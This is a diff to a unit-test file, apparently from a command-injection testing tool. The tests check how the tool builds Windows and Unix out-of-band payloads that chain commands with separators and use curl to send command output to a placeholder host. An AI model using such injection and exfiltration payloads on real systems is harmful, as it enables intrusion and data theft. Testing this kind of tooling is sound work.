@@ -28,12 +28,6 @@ from src.core.controller import checks
 
 SEPARATORS = (";", "&", "&&", "|", "||", settings.END_LINE.LF)
 
-"""
-The Windows curl exfiltration pipes the command's output into curl, and nothing on a cmd.exe target
-can hand curl a file in its place that this check can see work. Named until one can be verified.
-"""
-WINDOWS_CURL_EXFILTRATION = {("oob_payloads", "exfiltrate[curl]", "&"), ("oob_payloads", "exfiltrate[curl]", "&&")}
-
 class TheLexerReadsEachFamilyForWhatItIs(unittest.TestCase):
   """
   A separator is a family only where a shell or cmd.exe reads it as one. Counting characters would
@@ -88,7 +82,7 @@ class EveryBuilderCarriesOnlyItsOwnFamily(unittest.TestCase):
   """
   Every payload builder, under each separator, in both substitutions and on both platforms. A payload
   built on one family carries no other: a sink that passes only the separator under test must still
-  run all of it. The named exceptions are the exact set that still does not, and must stay exact.
+  run all of it. There is no named exception left.
   """
   def setUp(self):
     self._os = settings.TARGET_OS
@@ -129,7 +123,7 @@ class EveryBuilderCarriesOnlyItsOwnFamily(unittest.TestCase):
     self.assertEqual([], offenders)
 
   def test_no_oob_payload_carries_another_family(self):
-    offenders, observed = [], set()
+    offenders = []
     for target_os, transports in ((settings.OS.UNIX, oob_payloads.UNIX_TRANSPORTS),
                                   (settings.OS.WINDOWS, oob_payloads.WINDOWS_TRANSPORTS)):
       settings.TARGET_OS = target_os
@@ -146,14 +140,9 @@ class EveryBuilderCarriesOnlyItsOwnFamily(unittest.TestCase):
             extra = self._families(payload, target_os) - {FAMILIES[separator]}
             if not extra:
               continue
-            key = ("oob_payloads", label, separator)
-            if target_os == settings.OS.WINDOWS and key in WINDOWS_CURL_EXFILTRATION and extra == {"pipe"}:
-              observed.add(key)
-              continue
             offenders.append(label + " adds " + ",".join(sorted(extra)) + " under " + repr(separator) +
                              " on " + target_os)
     self.assertEqual([], offenders)
-    self.assertEqual(WINDOWS_CURL_EXFILTRATION, observed)
 
   def test_the_pipe_form_of_a_builder_is_unchanged_by_the_family_rule(self):
     # The pipe family keeps its pipes: changing it would leave the sink free to split the payload.
@@ -267,3 +256,36 @@ class TheUnixFileWriteRunsWhole(unittest.TestCase):
 
 if __name__ == "__main__":
   unittest.main()
+
+
+class TheWindowsCurlExfiltrationUnderAnAmpersandWritesAFileInsteadOfPiping(unittest.TestCase):
+  def setUp(self):
+    self._os = settings.TARGET_OS
+    settings.TARGET_OS = settings.OS.WINDOWS
+
+  def tearDown(self):
+    settings.TARGET_OS = self._os
+
+  def test_both_ampersand_separators_carry_no_pipe(self):
+    for separator in ("&", "&&"):
+      payload = oob_payloads.exfil_command("curl", "host.example", "echo Hello", separator=separator)
+      self.assertNotIn("|", payload)
+      self.assertIn("--data-binary @%temp%\\", payload)
+      self.assertIn(">%temp%\\", payload)
+
+  def test_the_file_is_read_by_the_same_name_it_was_written_under(self):
+    payload = oob_payloads.exfil_command("curl", "host.example", "echo Hello", separator="&")
+    written = payload.split(">")[1].split("&")[0]
+    read = payload.split("@")[1].split(" ")[0]
+    self.assertEqual(written, read)
+    self.assertTrue(payload.endswith(written))
+
+  def test_the_pipe_family_and_the_other_separators_keep_the_pipe(self):
+    for separator in ("|", "||"):
+      self.assertIn("|curl", oob_payloads.exfil_command("curl", "host.example", "echo Hello", separator=separator))
+
+  def test_unix_is_untouched(self):
+    settings.TARGET_OS = settings.OS.UNIX
+    payload = oob_payloads.exfil_command("curl", "host.example", "echo Hello", separator="&")
+    self.assertIn("/tmp/", payload)
+    self.assertNotIn("%temp%", payload)
